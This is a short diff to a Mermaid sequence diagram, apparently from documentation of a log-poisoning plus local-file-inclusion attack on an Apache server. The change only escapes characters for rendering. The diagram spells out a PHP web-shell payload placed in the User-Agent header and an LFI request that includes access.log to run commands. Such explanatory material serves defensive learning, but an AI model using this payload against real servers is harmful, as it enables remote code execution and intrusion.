@@ -129,7 +129,7 @@ sequenceDiagram
     participant Apache as Apache Web Server
     participant AccessLog as Server Log (/var/log/apache2/access.log)
     
-    Attacker->>Apache: Transmit HTTP GET request with PHP payload in User-Agent header:<br/>User-Agent: <?php system($_GET['cmd']); ?>
+    Attacker->>Apache: Transmit HTTP GET request with PHP payload in User-Agent header:<br/>User-Agent: #lt;?php system($_GET['cmd'])#59; ?#gt;
     Apache->>AccessLog: Writes full request entry into access.log containing raw PHP code!
     
     Attacker->>Apache: Invoke LFI parameter pointing to access.log:<br/>GET /index.php?page=/var/log/apache2/access.log&cmd=id
